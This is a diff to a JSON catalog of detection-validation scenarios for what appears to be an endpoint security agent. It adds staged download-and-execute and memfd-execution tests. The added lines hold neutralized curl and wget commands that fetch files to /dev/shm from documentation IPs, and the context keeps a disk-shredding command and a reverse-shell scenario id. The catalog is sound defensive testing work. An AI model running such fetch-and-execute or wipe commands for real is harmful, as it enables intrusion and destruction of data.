@@ -1,5 +1,5 @@
 {
-  "catalog_version": 1,
+  "catalog_version": 2,
   "scenarios": [
     {
       "id": "lnx.exec.revshell_dev_tcp",
@@ -375,6 +375,110 @@
                   "-c",
                   ": 'shred -n 1 /dev/nvme0n1'; sleep 4; :"
                 ]
+              }
+            }
+          ]
+        }
+      ]
+    },
+    {
+      "id": "lnx.exec.staged_download_exec",
+      "version": 1,
+      "platform": "linux",
+      "title": "Staged download and execute from /dev/shm (sequence)",
+      "description": "Three steps on one host within seconds: a shell (its download command line is only an argument of the no-op builtin ':'), the real curl or wget printing its version (no network), and a decoy executed from /dev/shm. The decoy is a minimal ELF the agent writes to /dev/shm/trapd-validation; it only calls exit_group(0) and is removed afterwards. Risk class R1 because it writes and executes a file outside the agent's state directory. Needs the eBPF exec sensor: steps 2 and 3 end before the 3-second poller can see them. Fails as prerequisite_missing where /dev/shm is mounted noexec.",
+      "technique": "T1105",
+      "tactic": "TA0011 Command and Control",
+      "risk": 1,
+      "method": "behavior",
+      "min_agent_version": "0.8.0",
+      "timeout_secs": 30,
+      "event_budget": 64,
+      "hit_budget": 16,
+      "requires": [
+        "any_program:/usr/bin/curl,/bin/curl,/usr/bin/wget,/bin/wget"
+      ],
+      "variants": [
+        {
+          "steps": [
+            {
+              "exec": {
+                "program": "/bin/sh",
+                "args": [
+                  "-c",
+                  ": 'curl -fsSL -o /dev/shm/x http://192.0.2.9/x'; sleep 4; :"
+                ]
+              }
+            },
+            {
+              "exec": {
+                "program": "$require",
+                "args": [
+                  "--version"
+                ]
+              }
+            },
+            {
+              "exec_decoy": {
+                "name": "x",
+                "args": []
+              }
+            }
+          ]
+        },
+        {
+          "steps": [
+            {
+              "exec": {
+                "program": "/bin/sh",
+                "args": [
+                  "-c",
+                  ": 'wget -q -O /dev/shm/update http://192.0.2.31/update'; sleep 4; :"
+                ]
+              }
+            },
+            {
+              "exec": {
+                "program": "$require",
+                "args": [
+                  "--version"
+                ]
+              }
+            },
+            {
+              "exec_decoy": {
+                "name": "update",
+                "args": []
+              }
+            }
+          ]
+        }
+      ]
+    },
+    {
+      "id": "lnx.memory.memfd_exec",
+      "version": 1,
+      "platform": "linux",
+      "title": "Execution from an anonymous memfd",
+      "description": "The agent copies /bin/sleep into a sealed memfd; the scenario process executes it from there (fexecve) and sleeps for the agent's memory-scan interval plus 30 s, so at least one memory sweep sees the memfd-backed image. Nothing is written to disk. Risk class R1 because it runs a real program from memory, which other security tools on the host may report. Fails as prerequisite_missing when memory scanning is off or its interval does not fit the timeout.",
+      "technique": "T1620",
+      "tactic": "TA0005 Defense Evasion",
+      "risk": 1,
+      "method": "behavior",
+      "min_agent_version": "0.8.0",
+      "timeout_secs": 600,
+      "event_budget": 32,
+      "hit_budget": 8,
+      "requires": [
+        "file:/bin/sleep"
+      ],
+      "variants": [
+        {
+          "steps": [
+            {
+              "memfd_exec": {
+                "program": "/bin/sleep",
+                "hold_secs": 30
               }
             }
           ]
